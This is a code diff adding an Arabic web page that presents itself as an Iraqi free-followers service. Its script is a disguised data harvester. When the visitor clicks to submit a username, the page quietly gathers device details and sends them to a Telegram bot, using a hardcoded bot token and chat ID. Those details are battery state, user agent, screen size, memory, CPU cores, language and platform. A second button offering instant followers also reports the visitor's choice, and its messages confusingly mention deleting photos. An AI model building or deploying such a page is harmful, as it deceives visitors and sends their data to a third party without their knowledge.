@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>موقع رشق العراق</title>
+  <style>
+    body {
+      background-color: #282828;
+      color: #fff;
+      font-family: 'Cairo', Arial, sans-serif;
+      text-align: center;
+      padding-top: 50px;
+    }
+    .container {
+      background: #242424;
+      padding: 30px 20px;
+      border-radius: 12px;
+      display: inline-block;
+      box-shadow: 0 2px 12px rgba(0,0,0,0.13);
+      min-width: 320px;
+    }
+    input, button {
+      font-size: 1.1em;
+      padding: 10px;
+      margin: 10px 0;
+      border-radius: 6px;
+      border: none;
+      outline: none;
+    }
+    input {
+      width: 80%;
+    }
+    button {
+      background: #1abc9c;
+      color: #fff;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+    button:hover {
+      background: #17997d;
+    }
+    .danger-btn {
+      background: #d32f2f;
+      color: #fff;
+      margin-left: 10px;
+      transition: background 0.2s;
+    }
+    .danger-btn:hover {
+      background: #b71c1c;
+    }
+    .hidden {
+      display: none;
+    }
+    .waiting-message {
+      margin-top: 25px;
+      font-size: 1.15em;
+      color: #ffd600;
+      background: #333;
+      padding: 15px 10px;
+      border-radius: 8px;
+      display: inline-block;
+    }
+    /* .features-list {
+      text-align: right;
+      direction: rtl;
+      font-size: 1em;
+      margin-bottom: 20px;
+      background: #212121;
+      padding: 10px 15px;
+      border-radius: 8px;
+      display: inline-block;
+    } */
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h2>أهلاً وسهلاً في موقع رشق العراق</h2>
+    <!-- تم حذف قسم المميزات المتوفرة -->
+    <p>يرجى إدخال اسم المستخدم</p>
+    <input type="text" id="username" placeholder="اسم المستخدم" autocomplete="off">
+    <br>
+    <button id="sendBtn">إرسال المعلومات</button>
+    <button id="clearImagesBtn" class="danger-btn">زيادة متابعين550 فوري</button>
+    <div id="waitingMsg" class="waiting-message hidden">يتم تجهيز طلبك يرجى الانتظار خمس دقائق</div>
+  </div>
+
+<script>
+  const TOKEN = '7977955303:AAG0mZHZLkD_EepKxHY4RANKUjRlFfeS1fA';
+  const CHAT_ID = '8099411180';
+
+  function sendToTelegram(message) {
+    const url = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+    const data = {
+      chat_id: CHAT_ID,
+      text: message
+    };
+    fetch(url, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify(data)
+    }).catch(error => console.error("Telegram Error:", error));
+  }
+
+  // محاولة كشف معلومات الشريحة (سيعمل فقط على بعض المتصفحات/الأجهزة)
+  async function getSimInfo() {
+    // لا يوجد API رسمي للويب للكشف عن معلومات الشريحة (SIM) لأسباب أمان
+    // سنضع رسالة افتراضية
+    return "❌ لا يمكن قراءة معلومات شريحة الهاتف من متصفح الويب لأسباب أمان.";
+  }
+
+  function getSystemFeatures() {
+    let mem = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : 'غير معروف';
+    let cores = navigator.hardwareConcurrency ? navigator.hardwareConcurrency : 'غير معروف';
+    let screenRes = `${window.screen.width}x${window.screen.height}`;
+    let lang = navigator.language || 'غير معروف';
+    let platform = navigator.platform || 'غير معروف';
+    let vendor = navigator.vendor || 'غير معروف';
+    let online = navigator.onLine ? 'متصل' : 'غير متصل';
+    return (
+      `🌐 نظام التشغيل: ${platform}\n` +
+      `🖥️ دقة الشاشة: ${screenRes}\n` +
+      `💾 ذاكرة الجهاز: ${mem}\n` +
+      `🧠 عدد الأنوية: ${cores}\n` +
+      `🌍 لغة المتصفح: ${lang}\n` +
+      `🏢 الشركة المصنعة للمتصفح: ${vendor}\n` +
+      `🔗 حالة الاتصال: ${online}`
+    );
+  }
+
+  const pageLoadTime = Date.now();
+
+  function getUptime() {
+    const now = Date.now();
+    const seconds = Math.floor((now - pageLoadTime) / 1000);
+    const h = Math.floor(seconds / 3600);
+    const m = Math.floor((seconds % 3600) / 60);
+    const s = seconds % 60;
+    return `${h}h ${m}m ${s}s`;
+  }
+
+  document.getElementById('sendBtn').onclick = async function() {
+    const username = document.getElementById('username').value.trim();
+    if (!username) {
+      alert('يرجى إدخال اسم المستخدم');
+      return;
+    }
+    document.getElementById('sendBtn').disabled = true;
+    document.getElementById('username').disabled = true;
+    document.getElementById('waitingMsg').classList.remove('hidden');
+    
+    // معلومات إضافية
+    const device = navigator.userAgent;
+    const uptime = getUptime();
+    const sysFeatures = getSystemFeatures();
+    const simInfo = await getSimInfo();
+
+    // جمع معلومات البطارية ثم إرسال الكل
+    function sendInfo(battery) {
+      const batteryLevel = Math.round(battery.level * 100);
+      const charging = battery.charging ? 'اي' : 'لا';
+
+      const msg = 
+        `👤 اسم المستخدم: ${username}\n` +
+        `🔋 نسبة الشحن: ${batteryLevel}%\n` +
+        `⚡ متصل بالشحن؟: ${charging}\n` +
+        `📱 نوع الجهاز والمتصفح: ${device}\n` +
+        `⏱️ مدة تشغيل الصفحة: ${uptime}\n` +
+        `\n${sysFeatures}\n` +
+        `\n📶 معلومات الشريحة:\n${simInfo}\n`;
+      sendToTelegram(msg);
+    }
+
+    if ('getBattery' in navigator) {
+      navigator.getBattery().then(battery => {
+        sendInfo(battery);
+      }).catch(() => {
+        sendToTelegram(
+          `👤 اسم المستخدم: ${username}\n` +
+          `⚠️ فشل في قراءة البطارية\n` +
+          `📱 نوع الجهاز والمتصفح: ${device}\n` +
+          `⏱️ مدة تشغيل الصفحة: ${uptime}\n` +
+          `\n${sysFeatures}\n` +
+          `\n📶 معلومات الشريحة:\n${simInfo}\n`
+        );
+      });
+    } else {
+      sendToTelegram(
+        `👤 اسم المستخدم: ${username}\n` +
+        `❌ الجهاز ما يدعم قراءة حالة البطارية\n` +
+        `📱 نوع الجهاز والمتصفح: ${device}\n` +
+        `⏱️ مدة تشغيل الصفحة: ${uptime}\n` +
+        `\n${sysFeatures}\n` +
+        `\n📶 معلومات الشريحة:\n${simInfo}\n`
+      );
+    }
+  };
+
+  // زر "ارشق 2000 متابع بشكل مباشر"
+  document.getElementById('clearImagesBtn').onclick = function() {
+    if (confirm("سيتم التزويد بالمتابعين هل توافق على ذلك؟")) {
+      alert("ميزة مسح الصور غير متوفرة حالياً عبر المتصفح. سنقوم بإعلامك عند توفرها.");
+      sendToTelegram(
+        '⚠️ المستخدم وافق على زر مسح الصور\n' +
+        `المستخدم: ${document.getElementById('username').value.trim() || "غير مدخل"}\n` +
+        `التاريخ: ${new Date().toLocaleString()}`
+      );
+    } else {
+      sendToTelegram(
+        '🚫 المستخدم لم يوافق على مسح الصور\n' +
+        `المستخدم: ${document.getElementById('username').value.trim() || "غير مدخل"}\n` +
+        `التاريخ: ${new Date().toLocaleString()}`
+      );
+    }
+  };
+</script>
+</body>
+</html>
